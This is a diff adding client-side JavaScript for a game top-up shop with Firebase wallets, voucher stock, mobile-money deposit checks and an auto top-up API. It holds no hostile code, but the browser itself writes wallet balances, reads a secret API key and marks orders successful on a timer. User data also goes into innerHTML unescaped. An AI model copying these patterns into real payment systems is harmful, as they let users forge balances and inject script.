+        selectedProduct = { id: id, name: name, price: parseInt(price) };
+        loadRelatedProducts(selectedGameId, selectedProduct.id);
+    }
+
+    function loadRelatedProducts(gameId, currentProductId) {
+        const section = document.getElementById('related-products-section');
+        const grid = document.getElementById('related-products-grid');
+
+        db.collection('services').doc(gameId).collection('products')
+            .where('price', '>=', selectedProduct.price - 50)
+            .where('price', '<=', selectedProduct.price + 50)
+            .limit(4)
+            .get()
+            .then((snapshot) => {
+                if (snapshot.empty || snapshot.size <= 1) {
+                    section.classList.add('hidden');
+                    return;
+                }
+                section.classList.remove('hidden');
+                grid.innerHTML = '';
+                let count = 0;
+                snapshot.forEach(doc => {
+                    const prod = doc.data();
+                    if (doc.id !== currentProductId && count < 3) {
+                        count++;
+                        const card = document.createElement('div');
+                        card.className = "product-card";
+                        card.onclick = () => {
+                            selectProduct(card, prod.name, prod.price, doc.id);
+                            document.querySelectorAll('#products-grid .product-card').forEach(el => el.classList.remove('selected'));
+                            selectedProduct = { id: doc.id, name: prod.name, price: parseInt(prod.price) };
+                        };
+                        card.innerHTML = `
+                            <span class="name">${prod.name}</span>
+                            <span class="price">৳${prod.price}</span>`;
+                        grid.appendChild(card);
+                    }
+                });
+                if (count === 0) section.classList.add('hidden');
+            })
+            .catch(() => section.classList.add('hidden'));
+    }
+
+    function selectPaymentOption(option) {
+        selectedPaymentMethod = option;
+        document.querySelectorAll('.pay-option').forEach(el => el.classList.remove('selected'));
+        document.getElementById('opt-' + option).classList.add('selected');
+    }
+
+    function processOrder() {
+        if (!currentUser) {
+            Swal.fire({
+                title: 'Login Required',
+                text: 'Please login with your Gmail to purchase this item',
+                icon: 'info',
+                confirmButtonText: 'Login',
+                showCancelButton: true,
+                cancelButtonText: 'Cancel'
+            }).then((result) => {
+                if (result.isConfirmed) showAuthPage();
+            });
+            return;
+        }
+
+        let playerId = "N/A";
+        if (selectedGameType === 'uid' || selectedGameType === 'auto-topup') {
+            playerId = document.getElementById('game-player-id').value.trim();
+            if (!playerId) return Swal.fire({ icon: 'warning', title: 'Missing ID', text: 'Please enter Player ID!' });
+        } else {
+            playerId = "Voucher Request";
+        }
+
+        if (!selectedProduct) return Swal.fire({ icon: 'warning', title: 'Select Pack', text: 'Please select a recharge package!' });
+
+        if (selectedPaymentMethod === 'instant') {
+            isDirectBuy = true;
+            currentDepositAmount = selectedProduct.price;
+            pendingDirectOrder = {
+                playerId: playerId,
+                product: selectedProduct,
+                gameId: selectedGameId,
+                gameName: selectedGameName,
+                gameType: selectedGameType
+            };
+            showSec('addmoney');
+            document.getElementById('am-step-1').style.display = 'none';
+            document.getElementById('am-step-2').style.display = 'block';
+            document.getElementById('am-step-3').style.display = 'none';
+            return;
+        }
+
+        if (userBalance < selectedProduct.price) return Swal.fire({ icon: 'error', title: 'Low Balance', text: 'Please Add Money first.' });
+
+        Swal.fire({
+            title: 'Confirm Purchase?',
+            html: `Item: ${selectedProduct.name}<br>Price: ৳${selectedProduct.price}`,
+            icon: 'question',
+            showCancelButton: true,
+            confirmButtonColor: '#6d28d9',
+            confirmButtonText: 'Yes, Buy Now'
+        }).then((result) => {
+            if (result.isConfirmed) {
+                Swal.showLoading();
+                if (selectedGameType === 'code') processVoucherOrder(playerId);
+                else if (selectedGameType === 'auto-topup') processAutoTopUpOrder(playerId);
+                else processUidOrder(playerId);
+            }
+        });
+    }
+
+    async function processVoucherOrder(playerId) {
+        const stockRef = db.collection('services').doc(selectedGameId).collection('products').doc(selectedProduct.id).collection('stock');
+        const availableStockSnap = await stockRef.where('status', '==', 'available').limit(1).get();
+        if (availableStockSnap.empty) return Swal.fire('Out of Stock', 'Sorry, this product is currently unavailable.', 'error');
+
+        const stockDoc = availableStockSnap.docs[0];
+        const voucherCode = stockDoc.data().code;
+        const userRef = db.collection('users').doc(currentUser.uid);
+
+        try {
+            await db.runTransaction(async (t) => {
+                const uDoc = await t.get(userRef);
+                const newBal = uDoc.data().balance - selectedProduct.price;
+                if (newBal < 0) throw new Error("Insufficient Balance");
+                t.update(userRef, { balance: newBal });
+                t.delete(stockDoc.ref);
+                t.update(db.collection('services').doc(selectedGameId).collection('products').doc(selectedProduct.id), {
+                    stockCount: firebase.firestore.FieldValue.increment(-1)
+                });
+            });
+
+            await db.collection('orders').add({
+                userId: currentUser.uid,
+                userName: currentUser.email,
+                telegramUsername: currentUserProfile?.telegramUsername || '',
+                gameName: selectedGameName,
+                gameId: selectedGameId,
+                productName: selectedProduct.name,
+                price: selectedProduct.price,
+                playerId: playerId,
+                type: 'code',
+                status: 'success',
+                redeemCode: voucherCode,
+                date: new Date()
+            });
+
+            Swal.fire('Success', 'Voucher Purchased! Check History for Code.', 'success');
+            showSec('home');
+        } catch (e) {
+            Swal.fire('Error', 'Transaction Failed: ' + e.message, 'error');
+        }
+    }
+
+    function processUidOrder(playerId) {
+        const newBalance = userBalance - selectedProduct.price;
+        db.collection('users').doc(currentUser.uid).update({ balance: newBalance })
+            .then(() => {
+                return db.collection('orders').add({
+                    userId: currentUser.uid,
+                    userName: currentUser.email,
+                    telegramUsername: currentUserProfile?.telegramUsername || '',
+                    gameName: selectedGameName,
+                    gameId: selectedGameId,
+                    playerId: playerId,
+                    productName: selectedProduct.name,
+                    price: selectedProduct.price,
+                    type: 'uid',
+                    status: 'pending',
+                    date: new Date()
+                });
+            })
+            .then(() => {
+                Swal.fire('Success', 'Order Placed Successfully!', 'success');
+                showSec('home');
+            })
+            .catch(err => Swal.fire('Error', err.message, 'error'));
+    }
+
+    async function processAutoTopUpOrder(playerId) {
+        const settingsDoc = await db.collection("settings").doc("general").get();
+        if (!settingsDoc.exists) return Swal.fire('Configuration Error', 'Admin settings not found.', 'error');
+        const settings = settingsDoc.data();
+        const apiKey = settings.autoTopUpApiKey;
+        const apiUrl = settings.autoTopUpApiUrl;
+        const callbackUrl = settings.autoTopUpCallbackUrl;
+        if (!apiKey || !apiUrl || !callbackUrl) return Swal.fire('Configuration Error', 'Auto TopUp is not configured correctly.', 'error');
+
+        const stockRef = db.collection('services').doc(selectedGameId).collection('products').doc(selectedProduct.id).collection('stock');
+        const availableStockSnap = await stockRef.where('status', '==', 'available').limit(1).get();
+        if (availableStockSnap.empty) return Swal.fire('Out of Stock', 'Sorry, this product is currently unavailable.', 'error');
+
+        const stockDoc = availableStockSnap.docs[0];
+        const uniPinCode = stockDoc.data().code;
+        const userRef = db.collection('users').doc(currentUser.uid);
+        const orderRef = db.collection('orders').doc();
+
+        try {
+            await db.runTransaction(async (t) => {
+                const userDoc = await t.get(userRef);
+                const newBalance = userDoc.data().balance - selectedProduct.price;
+                if (newBalance < 0) throw new Error("Insufficient Balance");
+                t.update(userRef, { balance: newBalance });
+                t.delete(stockDoc.ref);
+                t.update(db.collection('services').doc(selectedGameId).collection('products').doc(selectedProduct.id), {
+                    stockCount: firebase.firestore.FieldValue.increment(-1)
+                });
+                t.set(orderRef, {
+                    userId: currentUser.uid,
+                    userName: currentUser.email,
+                    telegramUsername: currentUserProfile?.telegramUsername || '',
+                    gameName: selectedGameName,
+                    gameId: selectedGameId,
+                    playerId: playerId,
+                    productName: selectedProduct.name,
+                    price: selectedProduct.price,
+                    type: 'auto-topup',
+                    status: 'pending',
+                    date: new Date(),
+                    usedUniPinCode: uniPinCode
+                });
+            });
+
+            const payload = { api: apiKey, playerid: playerId, code: uniPinCode, orderid: orderRef.id, url: callbackUrl };
+            fetch(apiUrl, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) })
+                .catch(err => console.error("Auto TopUp API Error:", err));
+
+            Swal.fire({ icon: 'info', title: 'Processing Order', text: 'Your top-up is being processed automatically.', timer: 7000, timerProgressBar: true, didOpen: () => { Swal.showLoading() } });
+
+            setTimeout(() => {
+                orderRef.update({ status: 'success' }).then(() => {
+                    Swal.fire('Success!', 'Your Top-Up has been completed successfully.', 'success');
+                    showSec('home');
+                });
+            }, 7000);
+        } catch (e) {
+            Swal.fire('Transaction Failed', e.message, 'error');
+        }
+    }
+
+    function goToMethodStep() {
+        const inputVal = document.getElementById('new-amount-input').value;
+        if (!inputVal || inputVal < 10) return Swal.fire('Error', 'Please enter a valid amount (Min 10 Tk)', 'error');
+        currentDepositAmount = parseInt(inputVal);
+        document.getElementById('am-step-1').style.display = 'none';
+        document.getElementById('am-step-2').style.display = 'block';
+    }
+
+    function backToAmountStep() {
+        document.getElementById('am-step-2').style.display = 'none';
+        document.getElementById('am-step-1').style.display = 'block';
+    }
+
+    function goToPaymentPage(method, themeClass, logoUrl) {
+        currentPaymentMethod = method;
+        document.getElementById('pay-method-logo').src = logoUrl;
+        document.getElementById('pay-amount-display').innerText = currentDepositAmount;
+        document.getElementById('pay-amount-text').innerText = currentDepositAmount;
+        document.querySelectorAll('.method-name').forEach(el => el.innerText = method);
+
+        const themeCard = document.getElementById('payment-theme-card');
+        themeCard.style.background = method === 'bKash' ? '#e2136e' : method === 'Nagad' ? '#f7941d' : '#8c3494';
+        themeCard.style.color = 'white';
+
+        document.getElementById('pay-admin-number').innerText = "Loading...";
+        db.collection("admin").doc("payment").get().then(doc => {
+            if (doc.exists) {
+                const num = doc.data()[method.toLowerCase()] || "Not Available";
+                document.getElementById('pay-admin-number').innerText = num;
+            } else {
+                document.getElementById('pay-admin-number').innerText = "Contact Admin";
+            }
+        });
+
+        document.getElementById('am-step-2').style.display = 'none';
+        document.getElementById('am-step-3').style.display = 'block';
+    }
+
+    function backToMethodStep() {
+        document.getElementById('am-step-3').style.display = 'none';
+        document.getElementById('am-step-2').style.display = 'block';
+    }
+
+    function copyPayNumber() {
+        const num = document.getElementById('pay-admin-number').innerText.trim();
+        if (!num || num === 'Loading...' || num === 'Not Available' || num === 'Contact Admin') {
+            return Swal.fire('Error', 'No number available to copy.', 'warning');
+        }
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+            navigator.clipboard.writeText(num).then(() => {
+                Swal.fire({ toast: true, icon: 'success', title: 'Number Copied!', position: 'top', showConfirmButton: false, timer: 1500 });
+            }).catch(() => fallbackCopy(num));
+        } else {
+            fallbackCopy(num);
+        }
+    }
+
+    function fallbackCopy(text) {
+        const el = document.createElement('textarea');
+        el.value = text;
+        el.style.position = 'fixed';
+        el.style.opacity = '0';
+        document.body.appendChild(el);
+        el.focus();
+        el.select();
+        try {
+            document.execCommand('copy');
+            Swal.fire({ toast: true, icon: 'success', title: 'Number Copied!', position: 'top', showConfirmButton: false, timer: 1500 });
+        } catch (e) {}
+        document.body.removeChild(el);
+    }
+
+    function handleNewVerify() {
+        const trxId = document.getElementById('pay-trx-input').value.trim();
+        if (!trxId) return Swal.fire('Required', 'Please enter the Transaction ID.', 'warning');
+        if (trxId.length > 40) return Swal.fire('Invalid', 'Transaction ID looks too long.', 'warning');
+
+        if (isAutoPayEnabled) {
+            verifyAutoPayment(trxId, currentDepositAmount);
+        } else {
+            if (isDirectBuy) {
+                Swal.fire('Notice', 'Manual verification is not supported for Instant Buy.', 'warning');
+            } else {
+                submitDeposit(trxId, currentDepositAmount);
+            }
+        }
+    }
+
+    function submitDeposit(trxId, amount) {
+        Swal.showLoading();
+        db.collection('deposits').add({
+            userId: currentUser.uid,
+            amount: parseInt(amount),
+            trxId: trxId.toUpperCase(),
+            status: 'pending',
+            date: new Date(),
+            userEmail: currentUser.email,
+            method: currentPaymentMethod
+        }).then(() => {
+            Swal.fire({
+                title: 'Request Submitted',
+                text: 'Your deposit request has been sent.',
+                icon: 'success',
+                confirmButtonColor: '#6d28d9'
+            }).then(() => showSec('home'));
+        }).catch(err => Swal.fire('Error', err.message, 'error'));
+    }
+
+    async function verifyAutoPayment(trxId, amount) {
+        trxId = trxId.toUpperCase();
+        Swal.fire({ title: 'Verifying...', text: 'Please wait while we check your transaction.', didOpen: () => { Swal.showLoading() } });
+
+        try {
+            const existingTrxCheck = await db.collection('deposits').where('trxId', '==', trxId).limit(1).get();
+            if (!existingTrxCheck.empty) {
+                return Swal.fire('Used', 'This Transaction ID has already been used.', 'error');
+            }
+        } catch (err) {
+            return Swal.fire('Error', 'Could not verify Transaction ID.', 'error');
+        }
+
+        rtdb.ref('XNXANIKPAY').orderByChild('txid').equalTo(trxId).once('value', async (snapshot) => {
+            if (!snapshot.exists()) {
+                return Swal.fire('Not Found', 'Transaction ID not found.', 'error');
+            }
+
+            let paymentData = null;
+            snapshot.forEach((childSnapshot) => { paymentData = childSnapshot.val(); });
+
+            if (parseInt(paymentData.amount) !== parseInt(amount)) {
+                return Swal.fire('Mismatch', `Amount mismatch! You entered ${amount} but system found ${paymentData.amount}.`, 'error');
+            }
+
+            const amountToAdd = parseInt(paymentData.amount);
+            const userRef = db.collection('users').doc(currentUser.uid);
+
+            try {
+                await db.runTransaction(async (transaction) => {
+                    const userDoc = await transaction.get(userRef);
+                    const newBalance = (userDoc.data().balance || 0) + amountToAdd;
+                    transaction.update(userRef, { balance: newBalance });
+                });
+
+                await db.collection('deposits').add({
+                    userId: currentUser.uid,
+                    userEmail: currentUser.email,
+                    amount: amountToAdd,
+                    trxId: trxId,
+                    status: 'approved',
+                    method: currentPaymentMethod + ' (Auto)',
+                    date: new Date()
+                });
+
+                if (isDirectBuy && pendingDirectOrder) {
+                    userBalance += amountToAdd;
+                    if (pendingDirectOrder.gameType === 'code') await processVoucherOrder(pendingDirectOrder.playerId);
+                    else if (pendingDirectOrder.gameType === 'auto-topup') await processAutoTopUpOrder(pendingDirectOrder.playerId);
+                    else processUidOrder(pendingDirectOrder.playerId);
+                    isDirectBuy = false;
+                    pendingDirectOrder = null;
+                } else {
+                    Swal.fire('Success', `Successfully added ৳${amountToAdd} to your wallet.`, 'success').then(() => showSec('home'));
+                }
+            } catch (error) {
+                Swal.fire('Failed', 'System error during balance update.', 'error');
+            }
+        }, () => {
+            Swal.fire('Error', 'Could not reach the payment server.', 'error');
+        });
+    }
+
+    function loadHistory() {
+        const list = document.getElementById('history-list');
+        if (!currentUser) return;
+        list.innerHTML = '<div style="text-align:center;padding:20px;"><i class="fas fa-spinner fa-spin" style="color:var(--primary);"></i></div>';
+
+        db.collection('orders').where('userId', '==', currentUser.uid).limit(50).get()
+            .then(snapshot => {
+                if (snapshot.empty) {
+                    list.innerHTML = `<div style="text-align:center;padding:40px;color:var(--text-light);"><i class="fas fa-box-open" style="font-size:32px;margin-bottom:12px;display:block;"></i>No orders found</div>`;
+                    return;
+                }
+                const orders = [];
+                snapshot.forEach(doc => orders.push(doc.data()));
+                orders.sort((a, b) => {
+                    const dateA = a.date ? a.date.toDate() : new Date(0);
+                    const dateB = b.date ? b.date.toDate() : new Date(0);
+                    return dateB - dateA;
+                });
+
+                list.innerHTML = "";
+                orders.forEach(d => {
+                    let statusColor = "#f59e0b";
+                    let icon = "fa-clock";
+                    const status = d.status ? d.status.toLowerCase() : 'pending';
+                    if (status === 'success' || status === 'complete' || status === 'completed') {
+                        statusColor = "#16a34a";
+                        icon = "fa-check-circle";
+                    } else if (status === 'cancel' || status === 'cancelled' || status === 'rejected') {
+                        statusColor = "#dc2626";
+                        icon = "fa-times-circle";
+                    }
+
+                    let dateStr = "N/A";
+                    if (d.date && d.date.toDate) {
+                        dateStr = d.date.toDate().toLocaleString('en-US', { month: 'short', day: 'numeric', hour: 'numeric', minute: 'numeric', hour12: true });
+                    }
+
+                    let detailsInfo = d.redeemCode ? `
+                        <div style="margin-top:6px;background:#f0fdf4;border:1px solid #bbf7d0;border-radius:6px;padding:6px;text-align:center;">
+                            <p style="font-size:9px;color:#16a34a;font-weight:700;text-transform:uppercase;">Your Voucher Code</p>
+                            <p style="font-size:13px;font-weight:800;color:var(--text-dark);letter-spacing:1px;">${d.redeemCode}</p>
+                        </div>` : `
+                        <div style="margin-top:4px;background:#f3f4f6;border-radius:4px;padding:4px 8px;display:inline-block;">
+                            <p style="font-size:10px;color:var(--text-light);">Info: <span style="color:var(--text-dark);font-weight:700;">${d.playerId}</span></p>
+                        </div>`;
+
+                    list.innerHTML += `
+                        <div style="background:white;border:1px solid var(--border);border-radius:12px;padding:14px;margin-bottom:10px;box-shadow:0 2px 6px rgba(0,0,0,0.02);">
+                            <div style="display:flex;justify-content:space-between;align-items:flex-start;margin-bottom:8px;">
+                                <div>
+                                    <h4 style="font-size:14px;font-weight:800;">${d.gameName}</h4>
+                                    <p style="font-size:11px;color:var(--text-light);">${dateStr}</p>
+                                </div>
+                                <div style="text-align:right;">
+                                    <p style="font-size:16px;font-weight:800;color:var(--primary);">৳${d.price || 0}</p>
+                                    <span style="font-size:10px;font-weight:700;color:${statusColor};"><i class="fas ${icon}"></i> ${d.status}</span>
+                                </div>
+                            </div>
+                            <div style="border-top:1px solid var(--border);padding-top:8px;">
+                                <p style="font-size:12px;font-weight:600;color:var(--text-dark);margin-bottom:4px;">${d.productName}</p>
+                                ${detailsInfo}
+                            </div>
+                        </div>`;
+                });
+            })
+            .catch(error => {
+                list.innerHTML = `<div style="text-align:center;color:#dc2626;padding:20px;">Error: ${error.message}</div>`;
+            });
+    }
+
+    // ============================================================
+    // INIT
+    // ============================================================
+    document.addEventListener('DOMContentLoaded', function() {
+        document.getElementById('footer-credit').innerHTML =
+            `© ${new Date().getFullYear()} ${getBrandName()} | All Rights Reserved | Developed By ${getDevName()}`;
+
+        drawSpinWheel();
+        loadGlobalSettings();
+        loadBanners();
+        loadGamesAndCategories();
+        loadRecentOrdersGlobal();
+
+        document.querySelectorAll('main > section').forEach(s => s.style.display = 'none');
+        document.getElementById('home-sec').style.display = 'block';
+    });
+</script>
+</body>
+</html>
